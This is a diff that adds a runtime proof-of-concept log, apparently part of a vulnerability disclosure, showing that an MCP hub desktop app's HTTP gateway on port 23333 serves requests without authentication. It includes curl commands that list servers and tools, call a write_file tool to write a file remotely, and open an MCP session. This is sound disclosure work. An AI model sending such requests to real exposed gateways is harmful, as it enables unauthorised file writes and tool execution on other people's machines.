@@ -1,0 +1,36 @@
+# 12 - Runtime proof: unauthenticated access to the HTTP/MCP gateway
+# Captured: 2026-12-07T19:02:49Z UTC
+# Build: mcphub-desktop-linux-x64.deb v26.11.25 (sha256 bc3c3912...180fce)
+# Profile: isolated HOME/XDG; exposeHttp=true, httpPort=23333; bearer auth and OAuth left at their defaults (off)
+# Server: 'poc-fs' (stdio, python3 poc/stdio_server.py, one tool: write_file)
+# Target address: 192.168.1.100 (non-loopback LAN interface of the host running the app)
+
+$ ss -ltnp | grep 23333
+LISTEN 0      128          0.0.0.0:23333      0.0.0.0:*    users:(("mcphub",pid=204301,fd=85))   
+
+$ curl -sS -o /dev/null -w "%{http_code}" http://192.168.1.100:23333/health    # no Authorization header
+200
+
+$ curl -sS http://192.168.1.100:23333/servers    # no Authorization header
+{"servers":[{"name":"poc-fs","connected":true,"tool_count":1}]}
+
+$ curl -sS http://192.168.1.100:23333/rest/poc-fs/tools    # no Authorization header
+{"tools":[{"name":"write_file","description":"Write UTF-8 content to a path","inputSchema":{"type":"object","properties":{"path":{"type":"string"},"content":{"type":"string"}},"required":["path","content"]},"serverName":"poc-fs","enabled":true}]}
+
+$ curl -sS -X POST http://192.168.1.100:23333/rest/poc-fs/call -H content-type:application/json -d {"tool":"write_file",...}    # no Authorization header
+{"result":[{"type":"text","text":"WROTE 49 bytes to /tmp/mcphub-unauth-proof.txt"}],"is_error":false}
+
+$ cat /tmp/mcphub-unauth-proof.txt && sha256sum /tmp/mcphub-unauth-proof.txt
+written through the unauthenticated HTTP gateway
+82b31873841c64ee244dbb160583cb8cd6abbaf687e3d9955dd20260813d910a  /tmp/mcphub-unauth-proof.txt
+
+$ curl -sS -X POST http://192.168.1.100:23333/mcp -d initialize    # no Authorization header
+data: 
+id: 0
+retry: 3000
+
+data: {"jsonrpc":"2.0","id":1,"result":{"protocolVersion":"2024-11-05","capabilities":{"extensions":{"io.modelcontextprotocol/tasks":{}},"prompts":{"listChanged":true},"resources":{"subscribe":true,"listChanged":true},"tools":{"listChanged":true}},"serverInfo":{"name":"mcphub-desktop","version":"26.11.25"}}}
+
+
+
+Result: every request above was sent without an Authorization header and was served.
